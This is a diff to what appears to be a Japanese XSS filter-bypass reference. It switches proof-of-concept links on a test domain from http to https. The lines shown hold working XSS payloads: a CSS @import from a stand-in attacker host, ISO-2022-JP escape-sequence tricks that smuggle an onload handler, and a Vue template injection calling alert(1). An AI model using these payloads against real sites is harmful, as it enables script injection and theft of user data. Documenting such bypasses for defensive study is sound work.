@@ -139,7 +139,7 @@ https://vulnerabledoma.in/bypass/text?type=8&q=%3Cimg%20src=%22https://attacker/
 * http://www.businessinfo.co.uk/labs/talk/The_Sexy_Assassin.ppt
 * http://masatokinugawa.l0.cm/2015/10/css-based-attack-abusing-unicode-range.html
 
-http://vulnerabledoma.in/bypass/text?q=%3Cstyle%3E@import%20%27//attacker/test.css%27%3C/style%3E
+https://vulnerabledoma.in/bypass/text?q=%3Cstyle%3E@import%20%27//attacker/test.css%27%3C/style%3E
 ```html
 <style>@import '//attacker/test.css'</style>
 ```
@@ -238,9 +238,9 @@ ISO-2022-JPのHTML中において、`[0x1B](B`、`[0x1B](H`、`[0x1B](J`とい�
 * https://l0.cm/encodings/test3/
 
 PoC:
-* http://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Bnload=alert(1)%3E
-* http://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Hnload=alert(1)%3E
-* http://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Jnload=alert(1)%3E
+* https://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Bnload=alert(1)%3E
+* https://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Hnload=alert(1)%3E
+* https://vulnerabledoma.in/bypass/text?q=%3Cmeta%20charset=iso-2022-jp%3E%3Csvg%20o%1B(Jnload=alert(1)%3E
 ```html
 <meta charset=iso-2022-jp><svg o[0x1B](Bnload=alert(1)>
 ```
@@ -371,7 +371,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Cscript%20src=%22/js/angular1.6.4.min.
 
 PoC:
 
-(この例はChromeのみ) http://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=import%20href=/bypass/vue.html%3E%3Cdiv%20id=app%3E{{constructor.constructor(%27alert(1)%27)()}}
+(この例はChromeのみ) https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=import%20href=/bypass/vue.html%3E%3Cdiv%20id=app%3E{{constructor.constructor(%27alert(1)%27)()}}
 ```html
 <link rel=import href=/bypass/vue.html><div id=app>{{constructor.constructor('alert(1)')()}}
 ```
